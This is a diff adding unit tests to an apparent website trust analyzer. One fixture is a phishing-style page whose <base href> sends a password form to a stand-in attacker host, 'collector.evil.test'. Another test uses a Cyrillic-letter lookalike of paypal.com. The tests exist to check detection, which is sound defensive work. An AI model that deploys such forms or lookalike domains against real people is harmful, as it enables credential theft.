@@ -1697,3 +1697,16 @@ class AccuracyAndSpeedTests(unittest.TestCase):
         self.assertNotIn("k-123", post.call_args[0][0])
         self.assertTrue(analyzer.results["safe_browsing"]["threats_detected"])
         self.assertEqual(analyzer.blacklist_hits[0]["detail"], "SOCIAL_ENGINEERING")
+
+    def test_base_href_is_used_for_relative_form_actions(self):
+        analyzer = WebsiteTrustAnalyzer("example.com")
+        analyzer._fetch_url = lambda: SimpleNamespace(
+            url="https://example.com/login",
+            text="<base href='https://collector.evil.test/'><form action='/collect'><input type='password'></form>",
+        )
+        analyzer._check_content_analysis()
+        self.assertEqual(analyzer.score_components[-1].status, "danger")
+
+    def test_unicode_hostname_counts_as_idn(self):
+        rep, _ = self._reputation("https://p\u0430ypal.com")
+        self.assertTrue(rep["punycode"])
